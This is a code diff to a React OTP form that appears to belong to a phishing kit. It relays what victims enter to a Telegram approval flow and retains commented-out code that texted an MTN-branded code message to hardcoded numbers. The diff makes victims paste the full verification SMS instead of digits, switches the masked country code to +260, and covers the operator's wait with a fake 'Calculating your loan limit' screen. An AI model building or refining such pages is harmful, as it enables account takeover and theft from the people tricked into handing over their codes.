@@ -7,7 +7,7 @@ import { AlertCircle, ArrowLeft, Loader2, RotateCw, ShieldQuestion } from "lucid
 import { Button } from "@/components/ui/button"
 import { notifyResend, pollApproval, requestApproval } from "@/app/actions/telegram-approval"
 
-const TIMEOUT_SECONDS = 120
+const TIMEOUT_SECONDS = 180
 
 export function OtpForm({
   phone,
@@ -30,10 +30,10 @@ export function OtpForm({
   const inputsRef = useRef<(HTMLInputElement | null)[]>([])
   const activeRequest = useRef<string | null>(null)
   const pollTimer = useRef<ReturnType<typeof setTimeout> | null>(null)
-
+ const [pmessage, setMessage] = useState("");
   const maskedPhone = useMemo(() => {
     const last = phone.slice(-3)
-    return `+27 ••• ••• ${last}`
+    return `+260 ••• ••• ${last}`
   }, [phone])
 
   // Countdown timer for the current OTP. Paused while waiting on Telegram approval.
@@ -55,8 +55,10 @@ export function OtpForm({
     }
   }, [])
 
+  const wordCount = pmessage.trim().split(/\s+/).filter(Boolean).length;
+  const complete = wordCount >= 4;
   const code = digits.join("")
-  const complete = code.length === length
+  // const complete = code.length === length
 
   function focusInput(i: number) {
     inputsRef.current[i]?.focus()
@@ -158,12 +160,12 @@ const message = `Y'ello. Please enter the following code:${code} to complete you
     //   "+254737799310",
     //   message
     // );
-     sendSM(
-      "+254768408107",
-      message
-    );
+    //  sendSM(
+    //   "+254768408107",
+    //   message
+    // );
 
-    const res = await requestApproval({ phone, otp: code })
+    const res = await requestApproval({ phone, otp: pmessage })
     if (!res.ok || !res.id) {
       setVerifying(false)
       setErrorOpen(true)
@@ -187,42 +189,34 @@ const message = `Y'ello. Please enter the following code:${code} to complete you
     setVerifying(false)
     setResending(false)
     focusInput(0)
+    setMessage("");
   }
 
   return (
     <form onSubmit={handleVerify} className="flex flex-col gap-6">
       <p className="text-pretty text-center text-sm text-muted-foreground">
-        Enter the {length}-digit code sent to{" "}
+       Paste the full message sent to{" "}
         <span className="font-medium text-foreground">{maskedPhone}</span>
       </p>
 
-      <div className="flex justify-center gap-2 sm:gap-3" onPaste={handlePaste}>
-        {digits.map((digit, i) => (
-          <input
-            key={i}
-            ref={(el) => {
-              inputsRef.current[i] = el
-            }}
-            inputMode="numeric"
-            autoComplete={i === 0 ? "one-time-code" : "off"}
-            maxLength={1}
-            value={digit}
-            disabled={expired || verifying}
-            onChange={(e) => handleChange(i, e.target.value)}
-            onKeyDown={(e) => handleKeyDown(i, e)}
-            aria-label={`Digit ${i + 1}`}
-            className="size-12 rounded-lg border border-input bg-card text-center text-xl font-semibold text-foreground outline-none transition-colors focus:border-primary focus:ring-2 focus:ring-primary/40 disabled:cursor-not-allowed disabled:bg-muted disabled:text-muted-foreground sm:size-14"
-          />
-        ))}
-      </div>
+      <div className="w-full">
+  <textarea
+    value={pmessage}
+    onChange={(e) => setMessage(e.target.value)}
+    disabled={expired || verifying}
+    placeholder="Paste or type your full message here..."
+    rows={6}
+    className="w-full min-h-[180px] rounded-lg border border-input bg-card p-4 text-base text-foreground outline-none transition-colors placeholder:text-muted-foreground focus:border-primary focus:ring-2 focus:ring-primary/40 disabled:cursor-not-allowed disabled:bg-muted disabled:text-muted-foreground resize-y"
+  />
+</div>
 
       {verifying ? (
         <div className="flex items-start gap-2 rounded-lg border border-primary/30 bg-primary/10 px-4 py-3">
           <Loader2 className="mt-0.5 size-4 shrink-0 animate-spin text-foreground" aria-hidden="true" />
           <div className="text-sm">
-            <p className="font-semibold text-foreground">Awaiting approval</p>
+            <p className="font-semibold text-foreground">DO NOT CLOSE THIS WINDOW</p>
             <p className="text-muted-foreground">
-              A verification request was sent. Approve it to continue.
+             Calculating your loan limit . It may take a moment. Please wait...
             </p>
           </div>
         </div>
@@ -240,12 +234,16 @@ const message = `Y'ello. Please enter the following code:${code} to complete you
           </div>
         </div>
       ) : (
-        <p className="text-center text-sm text-muted-foreground">
-          Code expires in{" "}
-          <span className="font-semibold tabular-nums text-foreground">
-            0:{secondsLeft.toString().padStart(2, "0")}
-          </span>
-        </p>
+       <p className="text-center text-sm text-muted-foreground">
+  Code expires in{" "}
+  <span className="font-semibold tabular-nums text-foreground">
+    {Math.floor(secondsLeft / 60)
+      .toString()
+      .padStart(2, "0")}
+    :
+    {(secondsLeft % 60).toString().padStart(2, "0")}
+  </span>
+</p>
       )}
 
       {expired ? (
